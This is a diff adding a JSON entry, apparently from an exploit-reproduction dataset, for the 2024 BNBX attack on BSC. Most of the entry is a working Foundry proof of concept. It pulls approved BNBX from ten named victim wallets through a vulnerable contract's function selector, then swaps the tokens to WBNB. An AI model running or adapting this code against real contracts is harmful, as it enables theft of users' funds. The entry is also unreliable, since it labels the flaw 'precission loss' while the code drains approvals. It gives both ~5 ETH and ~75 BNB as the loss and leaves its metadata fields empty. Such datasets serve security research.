@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240427_bnbx",
+  "slug": "bnbx_precissionloss",
+  "vuln_type": "precission loss",
+  "protocol_name": "BNBX",
+  "attack_date": "2024-04-27",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BNBX - precission loss - Lost: ~75 $BNB - Lost: ~75 $BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~5 $ETH\n// Attacker : https://bscscan.com/address/0x123fa25c574bb3158ecf6515595932a92a1da510\n// Attack Contract : https://bscscan.com/address/0xe6e06030b33593d140f224fc1cdd1b8ffe99e50a\n// Vulnerable Contract : https://bscscan.com/address/0x389a9ae29fbe53cca7bc8b7a4d9d0a04078e1c24\n// Attack Tx : https://bscscan.com/tx/0xea88dc6dbd81d09c572b5849e0d4508598edcf8f11c9a995cd8fe7e6c194f39e\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    IERC20 BNBX = IERC20(0xF662457774bb0729028EA681BB2C001790999999);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IPancakePair WBNB_BNBX_LpPool = IPancakePair(0xAa3f145f854e12F1566548c01e74c1b9d98c634d);\n    IPancakeRouter PancakeRouter = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n\n    address BNBX_0x389a = 0x389A9AE29fbE53cca7bC8B7a4d9D0a04078e1C24;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 38_230_509 - 1);\n        vm.label(address(BNBX), \"BNBX\");\n        vm.label(address(WBNB), \"WBNB\");\n        vm.label(address(BNBX_0x389a), \"BNBX_0x389a\");\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Attacker WBNB balance before attack\", WBNB.balanceOf(address(this)));\n        // 10 victims as an example\n        address[] memory victims = new address[](10);\n        victims[0] = 0xE71F1d71aFe531bCd9b89f82D8a44B04F73b7146;\n        victims[1] = 0xe497e225407b5a305F5e359973bebD4A1986CF7e;\n        victims[2] = 0xD1616BfB6A2009Ee33Db9FCC3C646332E001797c;\n        victims[3] = 0xcc079F627311657c8A4B3D8EDA8742352B9dD4aC;\n        victims[4] = 0xB91aF0cE8bbd4b597eDa7B5194231Aa1B487b85C;\n        victims[5] = 0xb53905E26CA1F0106107772C1f48e6D035B4E0F1;\n        victims[6] = 0xAfA24DEE0c2AA82295E1d0e885eb44A81306442D;\n        victims[7] = 0x98C9440822B4A8F9A24E7ee34222E566F08c15E4;\n        victims[8] = 0x830a727B59477373Cf7bbB66fB4abf22afBBdF56;\n        victims[9] = 0x741b7870DBDCd8CceD6ae19bABA4Da814101484d;\n\n        for (uint256 i; i < victims.length; i++) {\n            uint256 allowance = BNBX.allowance(victims[i], address(BNBX_0x389a));\n            uint256 balance = BNBX.balanceOf(victims[i]);\n            uint256 available = balance <= allowance ? balance : allowance; // available USDT\n\n            if (available > 0) {\n                BNBX_0x389a.call(abi.encodeWithSelector(bytes4(0x11834d4c), victims[i]));\n            }\n        }\n        TOKENToWBNB();\n        emit log_named_decimal_uint(\"Attacker WBNB balance after attack\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function TOKENToWBNB() internal {\n        (uint256 reserveWBNB, uint256 reserveTOKEN,) = WBNB_BNBX_LpPool.getReserves();\n        uint256 amountOut;\n        BNBX.transfer(address(WBNB_BNBX_LpPool), BNBX.balanceOf(address(this)));\n\n        (uint256 reserveWBNB_after, uint256 reserveTOKEN_after,) = WBNB_BNBX_LpPool.getReserves();\n\n        amountOut = PancakeRouter.getAmountOut(reserveTOKEN_after - reserveTOKEN, reserveTOKEN, reserveWBNB);\n        WBNB_BNBX_LpPool.swap(amountOut, 0, address(this), \"\");\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/BNBX_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~75 $BNB"
+  }
+}
